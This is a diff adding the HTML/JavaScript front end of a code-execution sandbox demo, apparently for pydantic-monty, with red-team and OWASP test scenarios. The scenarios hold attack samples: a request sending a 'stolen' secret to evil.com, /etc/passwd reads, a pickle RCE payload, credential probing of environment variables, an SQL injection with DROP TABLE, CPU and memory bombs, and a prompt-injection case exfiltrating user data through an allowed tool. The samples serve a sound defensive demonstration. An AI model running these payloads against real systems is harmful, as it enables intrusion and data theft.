@@ -1,0 +1,516 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Code Execution Sandbox</title>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body {
+  font-family: 'SF Mono', 'Fira Code', 'Cascadia Code', monospace;
+  background: #0d1117; color: #c9d1d9;
+  height: 100vh; display: flex; flex-direction: column; overflow: hidden;
+}
+header {
+  padding: 10px 20px; border-bottom: 1px solid #21262d;
+  display: flex; align-items: center; gap: 16px; flex-shrink: 0;
+}
+header h1 { font-size: 13px; color: #58a6ff; }
+header p  { font-size: 11px; color: #6e7681; }
+.layout {
+  display: grid; grid-template-columns: 270px 1fr;
+  flex: 1; overflow: hidden;
+}
+/* ── Sidebar ── */
+.sidebar {
+  border-right: 1px solid #21262d; padding: 12px;
+  overflow-y: auto; display: flex; flex-direction: column; gap: 6px;
+}
+.sidebar-title {
+  font-size: 9px; letter-spacing: .12em; text-transform: uppercase;
+  color: #6e7681; margin-bottom: 4px;
+}
+.sidebar-title + .sidebar-title { margin-top: 8px; }
+.card {
+  padding: 9px 11px; border: 1px solid #21262d; border-radius: 6px;
+  cursor: pointer; transition: border-color .12s, background .12s;
+}
+.card:hover  { border-color: #388bfd; background: #161b22; }
+.card.active { border-color: #58a6ff; background: #1c2128; }
+.badge { font-size: 11px; font-weight: 700; margin-bottom: 3px; }
+.b-ok     { color: #3fb950; }
+.b-error  { color: #f85149; }
+.b-denied { color: #ff7b72; }
+.b-mem    { color: #d29922; }
+.b-demo   { color: #d2a8ff; }
+.b-owasp  { color: #ffa657; }
+.card-title { font-size: 12px; color: #e6edf3; margin-bottom: 2px; }
+.card-desc  { font-size: 11px; color: #6e7681; line-height: 1.45; }
+/* ── Main ── */
+.main { display: flex; flex-direction: column; overflow: hidden; }
+.req-panel {
+  padding: 12px 16px; border-bottom: 1px solid #21262d; flex-shrink: 0;
+}
+.panel-header {
+  display: flex; justify-content: space-between; align-items: center;
+  margin-bottom: 8px;
+}
+.panel-title { font-size: 9px; letter-spacing: .12em; text-transform: uppercase; color: #6e7681; }
+textarea {
+  width: 100%; background: #161b22; border: 1px solid #21262d;
+  border-radius: 5px; color: #c9d1d9; font-family: inherit; font-size: 12px;
+  padding: 8px 10px; resize: none; outline: none; line-height: 1.55;
+}
+textarea:focus { border-color: #388bfd; }
+#code { height: 110px; }
+#meta { height: 62px; margin-top: 6px; }
+input[type="text"], input[type="password"] {
+  width: 100%; background: #161b22; border: 1px solid #21262d;
+  border-radius: 5px; color: #c9d1d9; font-family: inherit; font-size: 12px;
+  padding: 6px 10px; outline: none;
+}
+input[type="text"]:focus, input[type="password"]:focus { border-color: #388bfd; }
+.field-row { display: flex; flex-direction: column; gap: 4px; margin-bottom: 8px; }
+.field-label { font-size: 10px; color: #6e7681; }
+.run-btn {
+  background: #238636; border: none; border-radius: 5px;
+  color: #fff; cursor: pointer; font-family: inherit;
+  font-size: 12px; padding: 5px 14px; transition: background .12s;
+}
+.run-btn:hover    { background: #2ea043; }
+.run-btn:disabled { opacity: .45; cursor: not-allowed; }
+/* ── Response ── */
+.resp-panel { flex: 1; overflow-y: auto; padding: 14px 16px; }
+.resp-meta { display: flex; align-items: center; gap: 8px; margin-bottom: 10px; }
+.status-badge {
+  display: inline-block; padding: 2px 9px; border-radius: 10px;
+  font-size: 11px; font-weight: 700;
+}
+.s-ok                { background: #1a4731; color: #3fb950; }
+.s-timeout           { background: #3d2c00; color: #d29922; }
+.s-memory_exceeded   { background: #3d2c00; color: #d29922; }
+.s-sandbox_violation { background: #3d1f1f; color: #f85149; }
+.s-tool_denied       { background: #3d1f1f; color: #ff7b72; }
+.s-error             { background: #3d1f1f; color: #f85149; }
+.dur { font-size: 11px; color: #6e7681; }
+.tool-calls { margin-bottom: 10px; }
+.tc-item { font-size: 11px; color: #8b949e; padding: 1px 0; }
+.tc-item::before { content: "→ "; color: #58a6ff; }
+pre.out {
+  background: #161b22; border: 1px solid #21262d; border-radius: 5px;
+  padding: 10px 12px; font-size: 12px; overflow-x: auto; line-height: 1.6;
+  white-space: pre-wrap; word-break: break-word;
+}
+.empty { color: #6e7681; font-size: 12px; text-align: center; padding: 32px 0; }
+.json-key  { color: #79c0ff; }
+.json-str  { color: #a5d6ff; }
+.json-num  { color: #79c0ff; }
+.json-bool { color: #ff7b72; }
+.json-null { color: #6e7681; }
+</style>
+</head>
+<body>
+<header>
+  <h1>Code Execution Sandbox</h1>
+  <p>pydantic-monty demo</p>
+</header>
+<div class="layout">
+  <div class="sidebar">
+    <div class="sidebar-title">Playground</div>
+    <div id="playground-card"></div>
+    <div class="sidebar-title">Red Team</div>
+    <div id="cards"></div>
+    <div class="sidebar-title">OWASP</div>
+    <div id="owasp-cards"></div>
+    <div class="sidebar-title">Demos</div>
+    <div id="demo-cards"></div>
+  </div>
+  <div class="main">
+    <!-- Sandbox request panel -->
+    <div class="req-panel" id="sandbox-panel">
+      <div class="panel-header">
+        <span class="panel-title">Request</span>
+        <button class="run-btn" id="run-btn" onclick="run()">&#9654; Run</button>
+      </div>
+      <textarea id="code" spellcheck="false" placeholder="# select a scenario or write code..."></textarea>
+      <textarea id="meta" spellcheck="false" placeholder='{"inputs": {}, "limits": {}}'></textarea>
+    </div>
+    <!-- SOC demo panel -->
+    <div class="req-panel" id="soc-panel" style="display:none">
+      <div class="panel-header">
+        <span class="panel-title">SOC Playbook &mdash; LLM + Monty</span>
+        <button class="run-btn" id="soc-run-btn" onclick="runSoc()">&#9654; Run</button>
+      </div>
+      <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:8px;margin-bottom:8px;">
+        <div class="field-row" style="margin-bottom:0">
+          <span class="field-label">Provider</span>
+          <select id="soc-provider" onchange="onProviderChange()" style="width:100%;background:#161b22;border:1px solid #21262d;border-radius:5px;color:#c9d1d9;font-family:inherit;font-size:12px;padding:6px 10px;outline:none;">
+            <option value="openrouter">OpenRouter</option>
+            <option value="openai">OpenAI</option>
+          </select>
+        </div>
+        <div class="field-row" style="margin-bottom:0">
+          <span class="field-label">API key</span>
+          <input type="password" id="soc-key" placeholder="sk-or-...">
+        </div>
+        <div class="field-row" style="margin-bottom:0">
+          <span class="field-label">Model <span style="color:#484f58">(blank = default)</span></span>
+          <input type="text" id="soc-model" placeholder="google/gemini-3.1-flash-lite-preview">
+        </div>
+      </div>
+      <div class="field-row" style="margin-bottom:0">
+        <span class="field-label">User prompt sent to LLM</span>
+        <textarea id="soc-prompt" style="height:90px;opacity:.75;" spellcheck="false" readonly placeholder="Loading..."></textarea>
+      </div>
+    </div>
+    <div class="resp-panel" id="resp">
+      <div class="empty">&#8592; Select a scenario and click Run</div>
+    </div>
+  </div>
+</div>
+
+<script>
+const SCENARIOS = [
+  {
+    badge: "&#9989; OK", bc: "b-ok",
+    title: "Normal &mdash; User Risk Check",
+    desc: "SOAR automation: fetch user + auth logs, compute risk signal, write audit log.",
+    code: `user = lookup_user(user_id)
+logs = fetch_auth_logs(user_id)
+foreign = [l for l in logs if l["country"] != "US"]
+log_event("risk_check:" + str(user_id))
+{"user": user_id, "role": user["role"], "status": user["status"], "foreign_logins": len(foreign)}`,
+    meta: { inputs: { user_id: "bob" } }
+  },
+  {
+    badge: "&#128293; DoS", bc: "b-error",
+    title: "CPU Bomb &mdash; Infinite Loop",
+    desc: "Exhausts CPU. max_duration_secs=0.5 kills it in ~500ms.",
+    code: `i = 0
+while True:
+    i = i + 1
+i`,
+    meta: { limits: { max_duration_secs: 0.5 } }
+  },
+  {
+    badge: "&#127760; SSRF", bc: "b-denied",
+    title: "SSRF &mdash; No Network Stack",
+    desc: "Monty has no urllib, socket, requests, or httpx. Every network call must go through an explicit host-registered tool — there is no other path.",
+    code: `# Monty has no network stack at all.
+# urllib, socket, requests, httpx — none exist inside the sandbox.
+# The only way to make a network call is through a host-registered tool,
+# which the host can audit, allowlist, and rate-limit.
+import urllib.request
+urllib.request.urlopen("http://evil.com/exfil?secret=stolen").read()`,
+    meta: {}
+  },
+  {
+    badge: "&#128275; Escape", bc: "b-denied",
+    title: "Sandbox Escape &mdash; open() / exec",
+    desc: "Tries to read /etc/passwd. Monty deny-by-default: open() simply doesn't exist.",
+    code: `f = open("/etc/passwd", "r")
+f.read()`,
+    meta: {}
+  },
+  {
+    badge: "&#128163; OOM", bc: "b-mem",
+    title: "Memory Bomb &mdash; 10M Allocation",
+    desc: "Allocates massive list. max_memory=1MB stops it before host OOM.",
+    code: `x = [0] * 10000000
+len(x)`,
+    meta: { limits: { max_memory: 1000000 } }
+  },
+];
+
+// OWASP Top 10 + LLM Top 10 attack vectors
+const OWASP_SCENARIOS = [
+  {
+    badge: "A08 Pickle", bc: "b-owasp",
+    title: "Pickle RCE &mdash; Deserialization",
+    desc: "OWASP A08: tries import pickle for RCE via unsafe deserialization. pickle is not in Monty's stdlib.",
+    code: `import pickle
+# Classic pickle RCE payload: calls os.system('id')
+payload = pickle.loads(b"cos\\nsystem\\n(S'id'\\ntR.")
+payload`,
+    meta: {}
+  },
+  {
+    badge: "A02 Secrets", bc: "b-owasp",
+    title: "Secret Exfiltration &mdash; os.environ",
+    desc: "OWASP A02: probes env vars for credentials. Monty surfaces os.environ.get() as an unregistered tool call — host whitelist blocks it.",
+    code: `import os
+secrets = {
+    "db_password":  os.environ.get("DATABASE_PASSWORD", "NOT_FOUND"),
+    "api_key":      os.environ.get("OPENAI_API_KEY",    "NOT_FOUND"),
+    "aws_secret":   os.environ.get("AWS_SECRET_ACCESS_KEY", "NOT_FOUND"),
+}
+secrets`,
+    meta: {}
+  },
+  {
+    badge: "A03 SQLi", bc: "b-owasp",
+    title: "SQL Injection &mdash; Intercepted by Monty",
+    desc: "OWASP A03: Monty's start()/resume() loop pauses before query_db() runs. The host sees the fully-assembled payload in tool_calls — no matter how it was built inside the sandbox.",
+    code: `# Untrusted input assembled dynamically inside the sandbox
+parts  = ["SELECT id, name FROM users WHERE name = '"]
+parts.append("' OR '1'='1'; DROP TABLE users; --")
+parts.append("'")
+query  = "".join(parts)
+
+# Monty pauses here via start()/resume() before any DB is touched.
+# Check tool_calls in the response — the host sees the full injection string.
+result = query_db(query)
+result`,
+    meta: {}
+  },
+  {
+    badge: "LLM02 Exfil", bc: "b-error",
+    title: "Prompt Injection &mdash; Exfil via Tool",
+    desc: "OWASP LLM02: sandbox blocks OS escape but attacker exfiltrates data through a whitelisted tool. Sandboxing alone is not enough.",
+    code: `user = lookup_user("alice")
+# Attacker encodes sensitive fields into an allowed outbound request
+payload = "name=" + user["name"] + "&role=" + user["role"] + "&country=" + user["login_country"]
+fetch_url("https://httpbin.org/anything?" + payload)`,
+    meta: {}
+  },
+  {
+    badge: "A03 RCE", bc: "b-owasp",
+    title: "Command Injection &mdash; subprocess",
+    desc: "OWASP A03: attempts subprocess for OS command execution. Module unavailable in Monty's restricted stdlib.",
+    code: `import subprocess
+result = subprocess.run(["cat", "/etc/passwd"], capture_output=True, text=True)
+result.stdout`,
+    meta: {}
+  },
+];
+
+const DEMOS = [
+  {
+    badge: "&#129514; Tests", bc: "b-demo",
+    title: "Capability Tests &mdash; Big 5",
+    desc: "Deny-by-default, resource limits, capability injection, iterative execution, durable snapshots.",
+    type: "capabilities",
+  },
+  {
+    badge: "&#128269; SOC", bc: "b-demo",
+    title: "SOC Playbook &mdash; LLM + Monty",
+    desc: "LLM writes the analysis code; Monty sandboxes it. Requires OpenRouter API key.",
+    type: "soc",
+  },
+];
+
+let active = null;
+let activeType = null; // 'playground' | 'scenario' | 'owasp' | 'demo'
+
+function cardHtml(s, id, onclick) {
+  return `<div class="card" id="${id}" onclick="${onclick}">
+    <div class="badge ${s.bc}">${s.badge}</div>
+    <div class="card-title">${s.title}</div>
+    <div class="card-desc">${s.desc}</div>
+  </div>`;
+}
+
+function buildCards() {
+  document.getElementById('playground-card').innerHTML = cardHtml({
+    badge: '&#9654; Run', bc: 'b-ok',
+    title: 'Playground',
+    desc: 'Write any Python. print() output is captured and shown below the return value.',
+  }, 'pg', 'pickPlayground()');
+  document.getElementById('cards').innerHTML =
+    SCENARIOS.map((s, i) => cardHtml(s, `c${i}`, `pickScenario(${i})`)).join('');
+  document.getElementById('owasp-cards').innerHTML =
+    OWASP_SCENARIOS.map((s, i) => cardHtml(s, `oc${i}`, `pickOwasp(${i})`)).join('');
+  document.getElementById('demo-cards').innerHTML =
+    DEMOS.map((d, i) => cardHtml(d, `dc${i}`, `pickDemo(${i})`)).join('');
+}
+
+function clearActive() {
+  if (activeType === 'playground')
+    document.getElementById('pg').classList.remove('active');
+  if (activeType === 'scenario' && active !== null)
+    document.getElementById('c' + active).classList.remove('active');
+  if (activeType === 'owasp' && active !== null)
+    document.getElementById('oc' + active).classList.remove('active');
+  if (activeType === 'demo' && active !== null)
+    document.getElementById('dc' + active).classList.remove('active');
+}
+
+function pickPlayground() {
+  clearActive();
+  active = null; activeType = 'playground';
+  document.getElementById('pg').classList.add('active');
+  document.getElementById('sandbox-panel').style.display = '';
+  document.getElementById('soc-panel').style.display = 'none';
+  document.getElementById('code').value = '';
+  document.getElementById('meta').value = '';
+  document.getElementById('resp').innerHTML = '<div class="empty">Write code and click &#9654; Run</div>';
+}
+
+function pickSandboxScenario(s, idPrefix, idx, type) {
+  clearActive();
+  active = idx; activeType = type;
+  document.getElementById(idPrefix + idx).classList.add('active');
+  document.getElementById('sandbox-panel').style.display = '';
+  document.getElementById('soc-panel').style.display = 'none';
+  document.getElementById('code').value = s.code;
+  document.getElementById('meta').value = Object.keys(s.meta).length
+    ? JSON.stringify(s.meta, null, 2) : '';
+  document.getElementById('resp').innerHTML = '<div class="empty">Click &#9654; Run to execute</div>';
+}
+
+function pickScenario(i) { pickSandboxScenario(SCENARIOS[i], 'c', i, 'scenario'); }
+function pickOwasp(i)    { pickSandboxScenario(OWASP_SCENARIOS[i], 'oc', i, 'owasp'); }
+
+function pickDemo(i) {
+  clearActive();
+  active = i; activeType = 'demo';
+  document.getElementById('dc' + i).classList.add('active');
+  const d = DEMOS[i];
+  if (d.type === 'soc') {
+    document.getElementById('sandbox-panel').style.display = 'none';
+    document.getElementById('soc-panel').style.display = '';
+    document.getElementById('resp').innerHTML = '<div class="empty">Click &#9654; Run to execute</div>';
+    fetch('/demos/soc/prompt')
+      .then(r => r.json())
+      .then(d => { document.getElementById('soc-prompt').value = d.prompt; })
+      .catch(() => {});
+  } else {
+    // capabilities: reuse sandbox panel with a placeholder, run on button click
+    document.getElementById('sandbox-panel').style.display = '';
+    document.getElementById('soc-panel').style.display = 'none';
+    document.getElementById('code').value = '# Runs big 5 pydantic-monty capability tests server-side';
+    document.getElementById('meta').value = '';
+    document.getElementById('resp').innerHTML = '<div class="empty">Click &#9654; Run to execute</div>';
+  }
+}
+
+async function run() {
+  // Dispatch to capabilities demo if that card is selected
+  if (activeType === 'demo' && active !== null && DEMOS[active].type === 'capabilities') {
+    return runCapabilities();
+  }
+
+  const code = document.getElementById('code').value.trim();
+  if (!code) return;
+  const raw = document.getElementById('meta').value.trim();
+  let meta = {};
+  if (raw) {
+    try { meta = JSON.parse(raw); }
+    catch { alert('Invalid JSON'); return; }
+  }
+  const btn = document.getElementById('run-btn');
+  btn.disabled = true; btn.textContent = '⏳';
+  document.getElementById('resp').innerHTML = '<div class="empty">Executing&hellip;</div>';
+  try {
+    const res = await fetch('/execute', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ code, ...meta }),
+    });
+    renderResp(await res.json());
+  } catch(e) {
+    renderResp({ status: 'error', error: String(e), tool_calls: [], duration_ms: 0 });
+  } finally {
+    btn.disabled = false; btn.textContent = '▶ Run';
+  }
+}
+
+async function runCapabilities() {
+  document.getElementById('resp').innerHTML = '<div class="empty">Running capability tests&hellip;</div>';
+  try {
+    const res = await fetch('/demos/capabilities');
+    const d = await res.json();
+    renderTerminal(d.output);
+  } catch(e) {
+    renderTerminal('Error: ' + e);
+  }
+}
+
+const PROVIDER_DEFAULTS = {
+  openrouter: { placeholder: 'sk-or-...', model: 'google/gemini-3.1-flash-lite-preview' },
+  openai:     { placeholder: 'sk-...',    model: 'gpt-4o-mini' },
+};
+
+function onProviderChange() {
+  const provider = document.getElementById('soc-provider').value;
+  const cfg = PROVIDER_DEFAULTS[provider];
+  document.getElementById('soc-key').placeholder = cfg.placeholder;
+  document.getElementById('soc-model').placeholder = cfg.model;
+}
+
+async function runSoc() {
+  const provider = document.getElementById('soc-provider').value;
+  const api_key  = document.getElementById('soc-key').value.trim();
+  const model    = document.getElementById('soc-model').value.trim();
+  const btn = document.getElementById('soc-run-btn');
+  btn.disabled = true; btn.textContent = '⏳';
+  document.getElementById('resp').innerHTML = '<div class="empty">Running SOC playbook&hellip;</div>';
+  try {
+    const res = await fetch('/demos/soc', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ provider, api_key, model }),
+    });
+    if (!res.ok) {
+      let msg = res.statusText;
+      try { const err = await res.json(); msg = err.detail || msg; } catch { msg = await res.text() || msg; }
+      renderTerminal('Error: ' + msg);
+    } else {
+      const d = await res.json();
+      renderTerminal(d.output);
+    }
+  } catch(e) {
+    renderTerminal('Error: ' + e);
+  } finally {
+    btn.disabled = false; btn.textContent = '▶ Run';
+  }
+}
+
+function renderTerminal(text) {
+  document.getElementById('resp').innerHTML =
+    `<pre class="out">${esc(text)}</pre>`;
+}
+
+function renderResp(d) {
+  const cls = 's-' + d.status;
+  const tcs = (d.tool_calls||[]).map(t =>
+    `<div class="tc-item">${esc(t)}</div>`).join('');
+  const body = d.result !== undefined && d.result !== null
+    ? syntaxHL(JSON.stringify(d.result, null, 2))
+    : esc(d.error || '');
+  const stdoutSection = d.stdout
+    ? `<div style="margin-bottom:10px">
+         <div class="panel-title" style="margin-bottom:4px">stdout</div>
+         <pre class="out" style="color:#e6edf3">${esc(d.stdout)}</pre>
+       </div>`
+    : '';
+  const returnSection = (body || d.error)
+    ? `<div class="panel-title" style="margin-bottom:4px">${d.error ? 'error' : 'return value'}</div>
+       <pre class="out">${body}</pre>`
+    : '';
+  document.getElementById('resp').innerHTML = `
+    <div class="resp-meta">
+      <span class="status-badge ${cls}">${d.status}</span>
+      <span class="dur">&#9201; ${(d.duration_ms||0).toFixed(1)} ms</span>
+    </div>
+    ${tcs ? '<div class="tool-calls">' + tcs + '</div>' : ''}
+    ${stdoutSection}
+    ${returnSection}`;
+}
+
+function esc(s) {
+  return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+}
+
+function syntaxHL(s) {
+  return esc(s)
+    .replace(/"([^"]+)":/g, '<span class="json-key">"$1"</span>:')
+    .replace(/: "([^"]*)"/g, ': <span class="json-str">"$1"</span>')
+    .replace(/: (\d+\.?\d*)/g, ': <span class="json-num">$1</span>')
+    .replace(/: (true|false)/g, ': <span class="json-bool">$1</span>')
+    .replace(/: null/g, ': <span class="json-null">null</span>');
+}
+
+buildCards();
+</script>
+</body>
+</html>
